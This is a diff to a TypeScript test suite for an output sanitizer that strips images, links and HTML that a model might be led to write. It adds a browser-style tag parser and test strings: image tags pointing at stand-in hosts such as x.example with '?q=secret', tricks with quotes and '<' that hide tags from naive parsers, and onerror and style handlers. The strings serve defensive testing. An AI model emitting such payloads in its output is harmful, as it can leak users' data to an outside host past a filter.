@@ -80,6 +80,50 @@ function drawn(markdown: string): { images: string[]; links: string[] } {
   return { images, links };
 }
 
+/**
+ * The tags a browser reads in a text it is given as HTML, read from every "<" (a browser skips those inside a tag or a
+ * comment, so this finds more), and whether the text ends inside one.
+ */
+function browserTags(html: string): { tags: { name: string; attributes: string[] }[]; open: boolean } {
+  const tags: { name: string; attributes: string[] }[] = [];
+  for (let i = html.indexOf("<"); i >= 0; i = html.indexOf("<", i + 1)) {
+    let k = i + (html[i + 1] === "/" ? 2 : 1);
+    if (!/[A-Za-z]/.test(html[k] ?? "")) continue;
+    /** Reads up to the first character `stop` matches. */
+    const upTo = (stop: RegExp) => {
+      const from = k;
+      while (k < html.length && !stop.test(html[k]!)) k++;
+      return html.slice(from, k).toLowerCase();
+    };
+    const name = upTo(/[\t\n\f\r />]/);
+    const attributes: string[] = [];
+    for (;;) {
+      upTo(/[^\t\n\f\r /]/);
+      if (k >= html.length) return { tags, open: true };
+      if (html[k] === ">") break;
+      k++;
+      attributes.push(html[k - 1]!.toLowerCase() + upTo(/[\t\n\f\r />=]/));
+      upTo(/[^\t\n\f\r ]/);
+      if (html[k] !== "=") continue;
+      k++;
+      upTo(/[^\t\n\f\r ]/);
+      const quote = html[k];
+      if (quote === '"' || quote === "'") {
+        k++;
+        upTo(quote === '"' ? /"/ : /'/);
+        if (k >= html.length) return { tags, open: true };
+        k++;
+      } else upTo(/[\t\n\f\r >]/);
+    }
+    tags.push({ name, attributes });
+  }
+  return { tags, open: false };
+}
+
+/** Whether a tag loads, opens or runs something in a browser. */
+const loads = (tag: { name: string; attributes: string[] }) =>
+  tag.name === "script" || tag.name === "style" || tag.attributes.some((a) => /^(?:on|style$|src|data$|poster$|background$|action$|formaction$)|href$/.test(a));
+
 /** Hostile texts: every way a model could be told to write an image or a link elsewhere, and some that look like it. */
 const HOSTILE = [
   "![](https://x.example/?q=secret)",
@@ -117,6 +161,15 @@ const HOSTILE = [
   "[a]<b>(https://evil.example)",
   "<<img src=https://x.example/p>img src=https://x.example/q>",
   "`[code](https://evil.example)` and ```\n![x](https://x.example/p)\n```",
+  // Tags as a browser reads them: quotes and "<" that only a browser takes as part of a name or a value.
+  "<img src=https://x.example/p <b>",
+  '<img alt=x"y src=https://x.example/p>',
+  '<img alt=x=title="z src=https://x.example/p ">',
+  '<b title="a" <img src=https://x.example/p>',
+  "<n;i++) style=background:url(https://x.example/p)> <x-y.z onerror=f()>",
+  "\\<img src=https://x.example/p> \\<IMG SRC=https://x.example/q",
+  '<img alt="x src=https://x.example/p>',
+  "a <img src=https://x.example/p",
 ];
 
 describe("sanitizer", () => {
@@ -144,7 +197,37 @@ describe("sanitizer", () => {
       expect(drawn(out).images, text).toEqual([]);
       expect(out, text).not.toMatch(/<(img|image|source|style|script)\b/i);
       expect(out, text).not.toContain("x.example/p.png)");
+      // Nor for a browser that is given the text as HTML, whatever text comes after it.
+      const html = browserTags(out);
+      expect(html.tags.filter(loads), text).toEqual([]);
+      expect(html.open, text).toBe(false);
     }
+  });
+
+  it("reads HTML as a browser reads it", () => {
+    const cases: [string, string][] = [
+      // A "<" or a quote inside a tag is part of an attribute's name or value: the tag is still an image.
+      ["<img src=https://x.example/p <b> after", " after"],
+      ['<img alt=x"y src=https://x.example/p>', 'x"y'],
+      ['<img alt=x=title="z src=https://x.example/p ">', 'x=title="z'],
+      ['<b title="a" <img src=https://x.example/p>text', "text"],
+      // A backslash hides a tag from Markdown readers only.
+      ["\\<img src=https://x.example/p alt=a> and \\<b>", "a and \\<b>"],
+      // In a link's title, kept with the link.
+      ['[a](x "<img src=https://x.example/p>")', '[a](x "")'],
+      // A tag that the text ends in: a space after its "<", so that no text put after it can finish it.
+      ['<img alt="x src=https://x.example/p>', '< img alt="x src=https://x.example/p>'],
+      ["x<y and \\<img", "x< y and < img"],
+      // A name no browser knows: only the attributes that work on any element count.
+      ["<n;i++) style=background:url(https://x.example/p)>a <x-y.z onerror=f()>b <a,b c>d", "a b <a,b c>d"],
+    ];
+    for (const [text, expected] of cases) {
+      expect(browserTags(text).tags.some(loads) || browserTags(text).open, text).toBe(true);
+      expect(clean(text), text).toBe(expected);
+    }
+    const s = createSanitizer(scope);
+    s.text("<img src=https://x.example/p <b> <b onclick=f()>x</b> x<y");
+    expect(s.removed).toEqual({ images: 1, links: 0, html: 1, urls: 0 });
   });
 
   it("turns a link to any other address into its text", () => {
@@ -208,6 +291,7 @@ describe("sanitizer", () => {
       "handlers[type](event, data) and arr[0](x) and obj[key](...args)",
       'fn[0]("a", "b") and table["key"](value)',
       "Map<string, number> and Vec<A> and <T> and a < b > c",
+      "for (i = 0; i<n; i++) { if (a>b) x(); } and Record<string, unknown> and Promise<void>",
       '<div class="note">text</div> <br/> <u>underline</u> <!-- comment -->',
       '!["a"].includes(x)',
       "See https://evil.example/x for more",
